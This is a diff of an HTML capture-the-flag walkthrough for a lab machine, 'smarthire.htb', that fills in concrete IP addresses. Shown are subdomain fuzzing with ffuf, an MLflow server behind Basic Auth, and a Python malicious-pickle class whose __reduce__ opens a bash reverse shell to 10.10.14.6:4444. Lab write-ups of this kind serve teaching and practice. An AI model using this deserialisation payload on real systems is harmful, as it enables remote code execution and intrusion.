@@ -1305,13 +1305,13 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     <section id="s1" class="card">
       <h2>1. Reconnaissance &amp; Subdomain Discovery</h2>
       <div class="draft-content">
-<p><strong>Target:</strong> <code>smarthire.htb</code> (<code>&lt;TARGET_IP&gt;</code>)</p>
+<p><strong>Target:</strong> <code>smarthire.htb</code> (<code>10.129.34.73</code>)</p>
 <p>We begin with initial port and service discovery to establish the attack surface. Only <code>SSH</code> (22) and <code>HTTP</code> (80) are exposed, with <code>HTTP</code> served by Nginx. Because modern web applications frequently host internal tools or dashboards on virtual hosts rather than exposing separate ports, we run host-header fuzzing against <code>smarthire.htb</code>:</p>
 <pre class="term"><code><span class="p">$</span> ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \
   -u http://smarthire.htb \
   -H "Host: FUZZ.smarthire.htb" -ac</code></pre>
 <p>The scan surfaces <code>models.smarthire.htb</code>, which returns <code>401 Unauthorized</code> with <code>WWW-Authenticate: Basic realm="mlflow"</code>. The realm points directly to an MLflow tracking/artifact server behind HTTP Basic Auth. We add both hostnames to <code>/etc/hosts</code> so curl, Python scripts, and browser requests resolve cleanly:</p>
-<pre class="term"><code><span class="p">$</span> echo "&lt;TARGET_IP&gt; smarthire.htb models.smarthire.htb" | sudo tee -a /etc/hosts</code></pre>
+<pre class="term"><code><span class="p">$</span> echo "10.129.34.73 smarthire.htb models.smarthire.htb" | sudo tee -a /etc/hosts</code></pre>
       </div>
     </section>
     <section id="s2" class="card">
@@ -1340,7 +1340,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 
 class Shell:
     def __reduce__(self):
-        return (os.system, ('bash -c "bash -i &gt;&amp; /dev/tcp/&lt;LHOST&gt;/&lt;LPORT&gt; 0&gt;&amp;1"',))
+        return (os.system, ('bash -c "bash -i &gt;&amp; /dev/tcp/10.10.14.6/4444 0&gt;&amp;1"',))
 
 with open('evil.pkl', 'wb') as f:
     f.write(pickle.dumps(Shell()))</code></pre>
@@ -1427,4 +1427,4 @@ with open('evil.pkl', 'wb') as f:
     </footer>
   </div>
 </body>
-                                                        </html>
+  </html>
